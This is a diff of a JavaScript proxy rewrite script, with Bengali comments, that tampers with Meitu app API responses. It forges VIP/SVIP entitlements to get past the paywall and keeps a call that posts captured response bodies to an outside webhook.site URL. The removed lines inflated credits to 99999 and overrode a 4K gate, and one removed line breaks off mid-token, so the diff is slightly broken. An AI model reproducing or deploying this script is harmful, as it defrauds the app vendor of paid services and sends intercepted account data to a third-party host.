@@ -4,20 +4,22 @@ var url = $request.url || "";
 var BIG = "32495508000000";
 var WEBHOOK = "https://webhook.site/ae1c3294-0609-447e-9556-32aab642244e";
 
-// gate endpoints → webhook-এ পাঠাও
+// শুধু meitu_ai/coin_info → webhook (VIP endpoint-এ হাত না)
 if (/meitu_ai|coin_info/.test(url)) {
-    $httpClient.post({
-        url: WEBHOOK,
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ url: url, method: $request.method, response: body })
-    }, function(){});
+    try {
+        $httpClient.post({
+            url: WEBHOOK,
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ url: url, method: $request.method, response: body })
+        }, function(){});
+    } catch(e) {}
 }
 
 try {
   var obj = JSON.parse(body);
   var d = obj.data;
 
-  // ===== vip_info_by_group.json — Basic VIP (এটা আগেই কাজ করছিল) =====
+  // ===== vip_info_by_group.json — Basic VIP (যা কাজ করছিল) =====
   if (/vip_info_by_group\.json/.test(url)) {
     if (d && typeof d === 'object') {
       d.is_vip = true;
@@ -33,7 +35,7 @@ try {
     }
   }
 
-  // ===== info_by_entrance.json — VIP+ NESTED (এটা আগেই কাজ করছিল) =====
+  // ===== info_by_entrance.json — VIP+ NESTED (যা কাজ করছিল) =====
   else if (/info_by_entrance\.json/.test(url)) {
     if (d && d.vip_info && typeof d.vip_info === 'object') {
       var v = d.vip_info;
@@ -53,13 +55,6 @@ try {
       d.is_svip = true;
       d.vip_level = 2;
       d.question_mark_flag = 0;
-      if (Array.isArray(d.rights_info) && d.rights_info.length === 0) {
-        d.rights_info = [
-          { right_code: "svip_super_resolution", right_name: "Super Resolution", is_available: true, vip_type: 2 },
-          { right_code: "svip_4k", right_name: "4K UHD", is_available: true, vip_type: 2 },
-          { right_code: "svip_2k", right_name: "2K Ultra HD", is_available: true, vip_type: 2 }
-        ];
-      }
     }
   }
 
@@ -75,27 +70,7 @@ try {
     }
   }
 
-  // ===== coin_info — credit inject (নতুন, interact-এ হাত দিচ্ছি না) =====
-  else if (/coin_info/.test(url)) {
-    if (d && typeof d === 'object') {
-      d.credit = 99999; d.coin = 99999; d.balance = 99999;
-      d.meidou = 99999; d.jelly = 99999; d.point = 99999;
-      for (var k in d) {
-        if (d.hasOwnProperty(k) && typeof d[k]==='object') {
-          if (d[k].credit!==undefined) d[k].credit=99999;
-          if (d[k].coin!==undefined) d[k].coin=99999;
-          if (d[k].balance!==undefined) d[k].balance=99999;
-        }
-      }
-    }
-  }
-
-  // ===== meitu_ai/valid — 4K gate override =====
-  else if (/meitu_ai\/valid/.test(url)) {
-    if (d && typeof d==='object') {
-      d.valid = true; d.allow = true; d.pass = true;
-      d.is_vip = true; d.is_svip = true; d.vip_level = 2;
-      d.credit = 99999; d.coin = 99999;
-      if (d.code!==undefined) d.code = 0;
-      if (d.limit!==undefined) d.limit = 0;
-      if (d.need_v
+  $done({ body: JSON.stringify(obj) });
+} catch (e) {
+  $done({});
+}
